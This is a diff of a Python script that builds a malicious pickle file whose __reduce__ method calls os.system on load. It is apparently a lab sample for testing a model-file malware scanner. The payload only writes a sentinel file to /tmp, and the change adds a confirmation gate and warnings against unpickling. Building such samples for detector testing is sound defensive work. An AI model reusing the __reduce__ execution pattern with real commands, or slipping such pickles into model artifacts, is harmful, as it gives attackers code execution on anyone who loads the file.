@@ -1,43 +1,42 @@
-"""Build a malicious pickle using __reduce__ to execute code on load.
+"""Build an explicitly gated pickle deserialization code-execution sample.
 
-Demonstrates the canonical pickle deserialization attack pattern:
-    class Payload:
-        def __reduce__(self):
-            return (os.system, ("echo pwned",))
-
-When an unsuspecting ML engineer calls pickle.load() or joblib.load() on
-this file, Python invokes os.system() with the attacker-controlled argument.
-Defender for AI Services flags files containing these opcodes as
-"embedded malware / unsafe operators."
-
-This lab payload writes a harmless sentinel file to /tmp so you can verify
-exploitation in a sandboxed environment. Never run this against anything
-you care about.
+The serialized object invokes a fixed local-only command if someone ignores
+the warning and unpickles it. It performs no network access and can only write
+one sentinel file under /tmp, but it is still executable untrusted data.
+Never load the generated artifact; inspect it with a non-executing scanner or
+``pickletools`` inside a disposable lab.
 """
+
 from __future__ import annotations
 
 import os
 import pickle
 from pathlib import Path
 
+from build_utils import atomic_artifact, require_unsafe_confirmation
+
+
+SENTINEL_COMMAND = (
+    "printf 'model load triggered bounded demo code execution\\n' "
+    "> /tmp/defender-ai-model-security-PWNED"
+)
+
 
 class ReducePayload:
-    """Calls os.system with a benign sentinel command on unpickle."""
+    """Invoke the fixed sentinel command if the artifact is deserialized."""
 
     def __reduce__(self):
-        cmd = "touch /tmp/defender-ai-model-security-PWNED && echo 'model load triggered RCE' > /tmp/defender-ai-model-security-PWNED"
-        return (os.system, (cmd,))
+        return (os.system, (SENTINEL_COMMAND,))
 
 
 def main(out_dir: Path) -> None:
-    out_dir.mkdir(parents=True, exist_ok=True)
-    out_path = out_dir / "malicious_reduce.pkl"
-    with out_path.open("wb") as f:
-        pickle.dump(ReducePayload(), f)
-    print(f"Wrote {out_path} ({out_path.stat().st_size} bytes)")
-    print("To verify exploitation in a sandbox:")
-    print(f"    python -c 'import pickle; pickle.load(open(\"{out_path}\", \"rb\"))'")
-    print("    ls -la /tmp/defender-ai-model-security-PWNED")
+    require_unsafe_confirmation()
+    out_path = out_dir.resolve(strict=False) / "malicious_reduce.pkl"
+    with atomic_artifact(out_dir, out_path.name) as temporary:
+        with temporary.open("wb") as stream:
+            pickle.dump(ReducePayload(), stream)
+    print(f"Wrote gated unsafe artifact {out_path} ({out_path.stat().st_size} bytes)")
+    print("Do not unpickle it. Use Defender CLI or pickletools for non-executing inspection.")
 
 
 if __name__ == "__main__":
